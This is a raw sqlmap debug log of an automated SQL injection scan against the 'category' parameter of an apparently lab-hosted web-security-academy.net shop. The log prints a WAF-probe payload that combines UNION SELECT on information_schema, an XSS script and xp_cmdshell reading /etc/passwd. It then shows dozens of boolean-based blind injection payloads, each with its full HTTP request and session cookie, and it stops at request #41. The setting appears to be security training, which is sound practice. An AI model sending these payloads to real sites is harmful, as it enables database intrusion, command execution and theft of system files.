@@ -1,0 +1,1774 @@
+        ___
+       __H__
+ ___ ___[,]_____ ___ ___  {1.10.8#stable}
+|_ -| . [']     | .'| . |
+|___|_  ["]_|_|_|__,|  _|
+      |_|V...       |_|   https://sqlmap.org
+
+[!] legal disclaimer: Usage of sqlmap for attacking targets without prior mutual consent is illegal. It is the end user's responsibility to obey all applicable local, state and federal laws. Developers assume no liability and are not responsible for any misuse or damage caused by this program
+
+[*] starting @ 13:11:16 /2026-11-18/
+
+[13:11:16] [DEBUG] cleaning up configuration parameters
+[?1049h[22;0;0t[1;24r(B[m[4l[?7h[24;1H[?1049l[23;0;0t[?1l>[13:11:16] [DEBUG] setting the HTTP timeout
+[13:11:16] [DEBUG] setting the HTTP User-Agent header
+[13:11:16] [DEBUG] creating HTTP requests opener object
+[13:11:16] [DEBUG] initializing the knowledge base
+[13:11:16] [DEBUG] setting the HTTP Referer header to the target URL
+[1/1] URL:
+GET https://0a96006d03e91f548037081100c30015.web-security-academy.net/filter?category=Gifts
+do you want to test this URL? [Y/n/q]
+> Y
+[13:11:16] [DEBUG] used the default behavior, running in batch mode
+[13:11:16] [INFO] testing URL 'https://0a96006d03e91f548037081100c30015.web-security-academy.net/filter?category=Gifts'
+[13:11:16] [INFO] using '/home/sqlmap-bench/.local/share/sqlmap/output/results-11182026_0111pm.csv' as the CSV results file in multiple targets mode
+[13:11:16] [DEBUG] resolving hostname '0a96006d03e91f548037081100c30015.web-security-academy.net'
+[13:11:20] [INFO] testing connection to the target URL
+[13:11:20] [TRAFFIC OUT] HTTP request [#1]:
+GET /filter?category=Gifts HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a96006d03e91f548037081100c30015.web-security-academy.net/filter
+Host: 0a96006d03e91f548037081100c30015.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:11:25] [DEBUG] declared web page charset 'utf-8'
+you have not declared cookie(s), while server wants to set its own ('session=fCF79DltWyD...q7wBlx2igf'). Do you want to use those [Y/n] Y
+[13:11:25] [DEBUG] used the default behavior, running in batch mode
+[13:11:25] [INFO] checking if the target is protected by some kind of WAF/IPS
+[13:11:25] [PAYLOAD] 2712 AND 1=1 UNION ALL SELECT 1,NULL,'<script>alert("XSS")</script>',table_name FROM information_schema.tables WHERE 2>1--/**/; EXEC xp_cmdshell('cat ../../../etc/passwd')#
+[13:11:25] [TRAFFIC OUT] HTTP request [#2]:
+GET /filter?category=Gifts&DVmh=2712%20AND%201%3D1%20UNION%20ALL%20SELECT%201%2CNULL%2C%27%3Cscript%3Ealert%28%22XSS%22%29%3C%2Fscript%3E%27%2Ctable_name%20FROM%20information_schema.tables%20WHERE%202%3E1--%2F%2A%2A%2F%3B%20EXEC%20xp_cmdshell%28%27cat%20..%2F..%2F..%2Fetc%2Fpasswd%27%29%23 HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a96006d03e91f548037081100c30015.web-security-academy.net/filter
+Cookie: session=fCF79DltWyD1d5PlovcmeIq7wBlx2igf
+Host: 0a96006d03e91f548037081100c30015.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:11:26] [INFO] testing if the target URL content is stable
+[13:11:26] [TRAFFIC OUT] HTTP request [#3]:
+GET /filter?category=Gifts HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a96006d03e91f548037081100c30015.web-security-academy.net/filter
+Cookie: session=fCF79DltWyD1d5PlovcmeIq7wBlx2igf
+Host: 0a96006d03e91f548037081100c30015.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:11:27] [INFO] target URL content is stable
+[13:11:27] [PAYLOAD] Gifts.",..)'),,
+[13:11:27] [TRAFFIC OUT] HTTP request [#4]:
+GET /filter?category=Gifts.%22%2C..%29%27%29%2C%2C HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a96006d03e91f548037081100c30015.web-security-academy.net/filter
+Cookie: session=fCF79DltWyD1d5PlovcmeIq7wBlx2igf
+Host: 0a96006d03e91f548037081100c30015.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:11:28] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[13:11:28] [WARNING] heuristic (basic) test shows that GET parameter 'category' might not be injectable
+[13:11:28] [PAYLOAD] Gifts'iXcuAU<'">)alEAel
+[13:11:28] [TRAFFIC OUT] HTTP request [#5]:
+GET /filter?category=Gifts%27iXcuAU%3C%27%22%3E%29alEAel HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a96006d03e91f548037081100c30015.web-security-academy.net/filter
+Cookie: session=fCF79DltWyD1d5PlovcmeIq7wBlx2igf
+Host: 0a96006d03e91f548037081100c30015.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:11:29] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[13:11:29] [INFO] testing for SQL injection on GET parameter 'category'
+[13:11:29] [INFO] testing 'AND boolean-based blind - WHERE or HAVING clause'
+[13:11:29] [PAYLOAD] Gifts' AND 2168=9938-- qSxF
+[13:11:29] [TRAFFIC OUT] HTTP request [#6]:
+GET /filter?category=Gifts%27%20AND%202168%3D9938--%20qSxF HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a96006d03e91f548037081100c30015.web-security-academy.net/filter
+Cookie: session=fCF79DltWyD1d5PlovcmeIq7wBlx2igf
+Host: 0a96006d03e91f548037081100c30015.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:11:29] [WARNING] reflective value(s) found and filtering out
+[13:11:29] [PAYLOAD] Gifts' AND 5096=5096-- yEoQ
+[13:11:29] [TRAFFIC OUT] HTTP request [#7]:
+GET /filter?category=Gifts%27%20AND%205096%3D5096--%20yEoQ HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a96006d03e91f548037081100c30015.web-security-academy.net/filter
+Cookie: session=fCF79DltWyD1d5PlovcmeIq7wBlx2igf
+Host: 0a96006d03e91f548037081100c30015.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:11:30] [PAYLOAD] Gifts') AND 3073=9004 AND ('gIKb'='gIKb
+[13:11:30] [TRAFFIC OUT] HTTP request [#8]:
+GET /filter?category=Gifts%27%29%20AND%203073%3D9004%20AND%20%28%27gIKb%27%3D%27gIKb HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a96006d03e91f548037081100c30015.web-security-academy.net/filter
+Cookie: session=fCF79DltWyD1d5PlovcmeIq7wBlx2igf
+Host: 0a96006d03e91f548037081100c30015.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:11:31] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[13:11:31] [PAYLOAD] Gifts') AND 5096=5096 AND ('PVQT'='PVQT
+[13:11:31] [TRAFFIC OUT] HTTP request [#9]:
+GET /filter?category=Gifts%27%29%20AND%205096%3D5096%20AND%20%28%27PVQT%27%3D%27PVQT HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a96006d03e91f548037081100c30015.web-security-academy.net/filter
+Cookie: session=fCF79DltWyD1d5PlovcmeIq7wBlx2igf
+Host: 0a96006d03e91f548037081100c30015.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:11:32] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[13:11:32] [PAYLOAD] Gifts')) AND 5328=9384 AND (('xASe'='xASe
+[13:11:32] [TRAFFIC OUT] HTTP request [#10]:
+GET /filter?category=Gifts%27%29%29%20AND%205328%3D9384%20AND%20%28%28%27xASe%27%3D%27xASe HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a96006d03e91f548037081100c30015.web-security-academy.net/filter
+Cookie: session=fCF79DltWyD1d5PlovcmeIq7wBlx2igf
+Host: 0a96006d03e91f548037081100c30015.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:11:33] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[13:11:33] [PAYLOAD] Gifts')) AND 5096=5096 AND (('jEfD'='jEfD
+[13:11:33] [TRAFFIC OUT] HTTP request [#11]:
+GET /filter?category=Gifts%27%29%29%20AND%205096%3D5096%20AND%20%28%28%27jEfD%27%3D%27jEfD HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a96006d03e91f548037081100c30015.web-security-academy.net/filter
+Cookie: session=fCF79DltWyD1d5PlovcmeIq7wBlx2igf
+Host: 0a96006d03e91f548037081100c30015.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:11:34] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[13:11:34] [PAYLOAD] Gifts'))) AND 6661=1993 AND ((('ELTi'='ELTi
+[13:11:34] [TRAFFIC OUT] HTTP request [#12]:
+GET /filter?category=Gifts%27%29%29%29%20AND%206661%3D1993%20AND%20%28%28%28%27ELTi%27%3D%27ELTi HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a96006d03e91f548037081100c30015.web-security-academy.net/filter
+Cookie: session=fCF79DltWyD1d5PlovcmeIq7wBlx2igf
+Host: 0a96006d03e91f548037081100c30015.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:11:34] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[13:11:34] [PAYLOAD] Gifts'))) AND 5096=5096 AND ((('bcyq'='bcyq
+[13:11:34] [TRAFFIC OUT] HTTP request [#13]:
+GET /filter?category=Gifts%27%29%29%29%20AND%205096%3D5096%20AND%20%28%28%28%27bcyq%27%3D%27bcyq HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a96006d03e91f548037081100c30015.web-security-academy.net/filter
+Cookie: session=fCF79DltWyD1d5PlovcmeIq7wBlx2igf
+Host: 0a96006d03e91f548037081100c30015.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:11:35] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[13:11:35] [PAYLOAD] Gifts' AND 5660=3142 AND 'BBxM'='BBxM
+[13:11:35] [TRAFFIC OUT] HTTP request [#14]:
+GET /filter?category=Gifts%27%20AND%205660%3D3142%20AND%20%27BBxM%27%3D%27BBxM HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a96006d03e91f548037081100c30015.web-security-academy.net/filter
+Cookie: session=fCF79DltWyD1d5PlovcmeIq7wBlx2igf
+Host: 0a96006d03e91f548037081100c30015.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:11:36] [PAYLOAD] Gifts' AND 5096=5096 AND 'UwXu'='UwXu
+[13:11:36] [TRAFFIC OUT] HTTP request [#15]:
+GET /filter?category=Gifts%27%20AND%205096%3D5096%20AND%20%27UwXu%27%3D%27UwXu HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a96006d03e91f548037081100c30015.web-security-academy.net/filter
+Cookie: session=fCF79DltWyD1d5PlovcmeIq7wBlx2igf
+Host: 0a96006d03e91f548037081100c30015.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:11:37] [PAYLOAD] Gifts') AND 2626=3287 AND ('qgFq' LIKE 'qgFq
+[13:11:37] [TRAFFIC OUT] HTTP request [#16]:
+GET /filter?category=Gifts%27%29%20AND%202626%3D3287%20AND%20%28%27qgFq%27%20LIKE%20%27qgFq HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a96006d03e91f548037081100c30015.web-security-academy.net/filter
+Cookie: session=fCF79DltWyD1d5PlovcmeIq7wBlx2igf
+Host: 0a96006d03e91f548037081100c30015.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:11:38] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[13:11:38] [PAYLOAD] Gifts') AND 5096=5096 AND ('mktm' LIKE 'mktm
+[13:11:38] [TRAFFIC OUT] HTTP request [#17]:
+GET /filter?category=Gifts%27%29%20AND%205096%3D5096%20AND%20%28%27mktm%27%20LIKE%20%27mktm HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a96006d03e91f548037081100c30015.web-security-academy.net/filter
+Cookie: session=fCF79DltWyD1d5PlovcmeIq7wBlx2igf
+Host: 0a96006d03e91f548037081100c30015.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:11:39] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[13:11:39] [PAYLOAD] Gifts')) AND 1091=1140 AND (('HNjf' LIKE 'HNjf
+[13:11:39] [TRAFFIC OUT] HTTP request [#18]:
+GET /filter?category=Gifts%27%29%29%20AND%201091%3D1140%20AND%20%28%28%27HNjf%27%20LIKE%20%27HNjf HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a96006d03e91f548037081100c30015.web-security-academy.net/filter
+Cookie: session=fCF79DltWyD1d5PlovcmeIq7wBlx2igf
+Host: 0a96006d03e91f548037081100c30015.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:11:39] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[13:11:39] [PAYLOAD] Gifts')) AND 5096=5096 AND (('PqZZ' LIKE 'PqZZ
+[13:11:39] [TRAFFIC OUT] HTTP request [#19]:
+GET /filter?category=Gifts%27%29%29%20AND%205096%3D5096%20AND%20%28%28%27PqZZ%27%20LIKE%20%27PqZZ HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a96006d03e91f548037081100c30015.web-security-academy.net/filter
+Cookie: session=fCF79DltWyD1d5PlovcmeIq7wBlx2igf
+Host: 0a96006d03e91f548037081100c30015.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:11:40] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[13:11:40] [PAYLOAD] Gifts%' AND 2919=9500 AND 'FFFr%'='FFFr
+[13:11:40] [TRAFFIC OUT] HTTP request [#20]:
+GET /filter?category=Gifts%25%27%20AND%202919%3D9500%20AND%20%27FFFr%25%27%3D%27FFFr HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a96006d03e91f548037081100c30015.web-security-academy.net/filter
+Cookie: session=fCF79DltWyD1d5PlovcmeIq7wBlx2igf
+Host: 0a96006d03e91f548037081100c30015.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:11:41] [PAYLOAD] Gifts%' AND 5096=5096 AND 'zexz%'='zexz
+[13:11:41] [TRAFFIC OUT] HTTP request [#21]:
+GET /filter?category=Gifts%25%27%20AND%205096%3D5096%20AND%20%27zexz%25%27%3D%27zexz HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a96006d03e91f548037081100c30015.web-security-academy.net/filter
+Cookie: session=fCF79DltWyD1d5PlovcmeIq7wBlx2igf
+Host: 0a96006d03e91f548037081100c30015.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:11:42] [PAYLOAD] Gifts' AND 1438=4645 AND 'JtXP' LIKE 'JtXP
+[13:11:42] [TRAFFIC OUT] HTTP request [#22]:
+GET /filter?category=Gifts%27%20AND%201438%3D4645%20AND%20%27JtXP%27%20LIKE%20%27JtXP HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a96006d03e91f548037081100c30015.web-security-academy.net/filter
+Cookie: session=fCF79DltWyD1d5PlovcmeIq7wBlx2igf
+Host: 0a96006d03e91f548037081100c30015.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:11:43] [PAYLOAD] Gifts' AND 5096=5096 AND 'dpPl' LIKE 'dpPl
+[13:11:43] [TRAFFIC OUT] HTTP request [#23]:
+GET /filter?category=Gifts%27%20AND%205096%3D5096%20AND%20%27dpPl%27%20LIKE%20%27dpPl HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a96006d03e91f548037081100c30015.web-security-academy.net/filter
+Cookie: session=fCF79DltWyD1d5PlovcmeIq7wBlx2igf
+Host: 0a96006d03e91f548037081100c30015.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:12:05] [PAYLOAD] Gifts") AND 4980=5866 AND ("coFV"="coFV
+[13:12:05] [TRAFFIC OUT] HTTP request [#24]:
+GET /filter?category=Gifts%22%29%20AND%204980%3D5866%20AND%20%28%22coFV%22%3D%22coFV HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a96006d03e91f548037081100c30015.web-security-academy.net/filter
+Cookie: session=fCF79DltWyD1d5PlovcmeIq7wBlx2igf
+Host: 0a96006d03e91f548037081100c30015.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:12:06] [PAYLOAD] Gifts") AND 5096=5096 AND ("drLW"="drLW
+[13:12:06] [TRAFFIC OUT] HTTP request [#25]:
+GET /filter?category=Gifts%22%29%20AND%205096%3D5096%20AND%20%28%22drLW%22%3D%22drLW HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a96006d03e91f548037081100c30015.web-security-academy.net/filter
+Cookie: session=fCF79DltWyD1d5PlovcmeIq7wBlx2igf
+Host: 0a96006d03e91f548037081100c30015.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:12:06] [PAYLOAD] Gifts")) AND 4131=1205 AND (("tXtm"="tXtm
+[13:12:06] [TRAFFIC OUT] HTTP request [#26]:
+GET /filter?category=Gifts%22%29%29%20AND%204131%3D1205%20AND%20%28%28%22tXtm%22%3D%22tXtm HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a96006d03e91f548037081100c30015.web-security-academy.net/filter
+Cookie: session=fCF79DltWyD1d5PlovcmeIq7wBlx2igf
+Host: 0a96006d03e91f548037081100c30015.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:12:07] [PAYLOAD] Gifts")) AND 5096=5096 AND (("qefQ"="qefQ
+[13:12:07] [TRAFFIC OUT] HTTP request [#27]:
+GET /filter?category=Gifts%22%29%29%20AND%205096%3D5096%20AND%20%28%28%22qefQ%22%3D%22qefQ HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a96006d03e91f548037081100c30015.web-security-academy.net/filter
+Cookie: session=fCF79DltWyD1d5PlovcmeIq7wBlx2igf
+Host: 0a96006d03e91f548037081100c30015.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:12:08] [PAYLOAD] Gifts" AND 4394=1726 AND "vFXE"="vFXE
+[13:12:08] [TRAFFIC OUT] HTTP request [#28]:
+GET /filter?category=Gifts%22%20AND%204394%3D1726%20AND%20%22vFXE%22%3D%22vFXE HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a96006d03e91f548037081100c30015.web-security-academy.net/filter
+Cookie: session=fCF79DltWyD1d5PlovcmeIq7wBlx2igf
+Host: 0a96006d03e91f548037081100c30015.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:12:09] [PAYLOAD] Gifts" AND 5096=5096 AND "FXBf"="FXBf
+[13:12:09] [TRAFFIC OUT] HTTP request [#29]:
+GET /filter?category=Gifts%22%20AND%205096%3D5096%20AND%20%22FXBf%22%3D%22FXBf HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a96006d03e91f548037081100c30015.web-security-academy.net/filter
+Cookie: session=fCF79DltWyD1d5PlovcmeIq7wBlx2igf
+Host: 0a96006d03e91f548037081100c30015.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:12:10] [PAYLOAD] Gifts") AND 4976=7903 AND ("CDsX" LIKE "CDsX
+[13:12:10] [TRAFFIC OUT] HTTP request [#30]:
+GET /filter?category=Gifts%22%29%20AND%204976%3D7903%20AND%20%28%22CDsX%22%20LIKE%20%22CDsX HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a96006d03e91f548037081100c30015.web-security-academy.net/filter
+Cookie: session=fCF79DltWyD1d5PlovcmeIq7wBlx2igf
+Host: 0a96006d03e91f548037081100c30015.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:12:11] [PAYLOAD] Gifts") AND 5096=5096 AND ("JkHf" LIKE "JkHf
+[13:12:11] [TRAFFIC OUT] HTTP request [#31]:
+GET /filter?category=Gifts%22%29%20AND%205096%3D5096%20AND%20%28%22JkHf%22%20LIKE%20%22JkHf HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a96006d03e91f548037081100c30015.web-security-academy.net/filter
+Cookie: session=fCF79DltWyD1d5PlovcmeIq7wBlx2igf
+Host: 0a96006d03e91f548037081100c30015.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:12:11] [PAYLOAD] Gifts" AND 8399=4187 AND "PSWu" LIKE "PSWu
+[13:12:11] [TRAFFIC OUT] HTTP request [#32]:
+GET /filter?category=Gifts%22%20AND%208399%3D4187%20AND%20%22PSWu%22%20LIKE%20%22PSWu HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a96006d03e91f548037081100c30015.web-security-academy.net/filter
+Cookie: session=fCF79DltWyD1d5PlovcmeIq7wBlx2igf
+Host: 0a96006d03e91f548037081100c30015.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:12:12] [PAYLOAD] Gifts" AND 5096=5096 AND "QCKo" LIKE "QCKo
+[13:12:12] [TRAFFIC OUT] HTTP request [#33]:
+GET /filter?category=Gifts%22%20AND%205096%3D5096%20AND%20%22QCKo%22%20LIKE%20%22QCKo HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a96006d03e91f548037081100c30015.web-security-academy.net/filter
+Cookie: session=fCF79DltWyD1d5PlovcmeIq7wBlx2igf
+Host: 0a96006d03e91f548037081100c30015.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:12:13] [PAYLOAD] Gifts' AND 9681=1379 OR 'eNEA'='fnNR
+[13:12:13] [TRAFFIC OUT] HTTP request [#34]:
+GET /filter?category=Gifts%27%20AND%209681%3D1379%20OR%20%27eNEA%27%3D%27fnNR HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a96006d03e91f548037081100c30015.web-security-academy.net/filter
+Cookie: session=fCF79DltWyD1d5PlovcmeIq7wBlx2igf
+Host: 0a96006d03e91f548037081100c30015.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:12:14] [PAYLOAD] Gifts' AND 5096=5096 OR 'PWqw'='AIPK
+[13:12:14] [TRAFFIC OUT] HTTP request [#35]:
+GET /filter?category=Gifts%27%20AND%205096%3D5096%20OR%20%27PWqw%27%3D%27AIPK HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a96006d03e91f548037081100c30015.web-security-academy.net/filter
+Cookie: session=fCF79DltWyD1d5PlovcmeIq7wBlx2igf
+Host: 0a96006d03e91f548037081100c30015.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:12:15] [PAYLOAD] Gifts) AND 5603=3033-- mQRw
+[13:12:15] [TRAFFIC OUT] HTTP request [#36]:
+GET /filter?category=Gifts%29%20AND%205603%3D3033--%20mQRw HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a96006d03e91f548037081100c30015.web-security-academy.net/filter
+Cookie: session=fCF79DltWyD1d5PlovcmeIq7wBlx2igf
+Host: 0a96006d03e91f548037081100c30015.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:12:16] [PAYLOAD] Gifts) AND 5096=5096-- wFqv
+[13:12:16] [TRAFFIC OUT] HTTP request [#37]:
+GET /filter?category=Gifts%29%20AND%205096%3D5096--%20wFqv HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a96006d03e91f548037081100c30015.web-security-academy.net/filter
+Cookie: session=fCF79DltWyD1d5PlovcmeIq7wBlx2igf
+Host: 0a96006d03e91f548037081100c30015.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:12:16] [PAYLOAD] Gifts) AND 2898=5050 AND (1826=1826
+[13:12:16] [TRAFFIC OUT] HTTP request [#38]:
+GET /filter?category=Gifts%29%20AND%202898%3D5050%20AND%20%281826%3D1826 HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a96006d03e91f548037081100c30015.web-security-academy.net/filter
+Cookie: session=fCF79DltWyD1d5PlovcmeIq7wBlx2igf
+Host: 0a96006d03e91f548037081100c30015.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:12:17] [PAYLOAD] Gifts) AND 5096=5096 AND (8363=8363
+[13:12:17] [TRAFFIC OUT] HTTP request [#39]:
+GET /filter?category=Gifts%29%20AND%205096%3D5096%20AND%20%288363%3D8363 HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a96006d03e91f548037081100c30015.web-security-academy.net/filter
+Cookie: session=fCF79DltWyD1d5PlovcmeIq7wBlx2igf
+Host: 0a96006d03e91f548037081100c30015.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:12:18] [PAYLOAD] Gifts)) AND 6643=1096 AND ((8357=8357
+[13:12:18] [TRAFFIC OUT] HTTP request [#40]:
+GET /filter?category=Gifts%29%29%20AND%206643%3D1096%20AND%20%28%288357%3D8357 HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a96006d03e91f548037081100c30015.web-security-academy.net/filter
+Cookie: session=fCF79DltWyD1d5PlovcmeIq7wBlx2igf
+Host: 0a96006d03e91f548037081100c30015.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:12:19] [PAYLOAD] Gifts)) AND 5096=5096 AND ((2730=2730
+[13:12:19] [TRAFFIC OUT] HTTP request [#41]:
+GET /filter?category=Gifts%29%29%20AND%205096%3D5096%20AND%20%28%282730%3D2730 HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
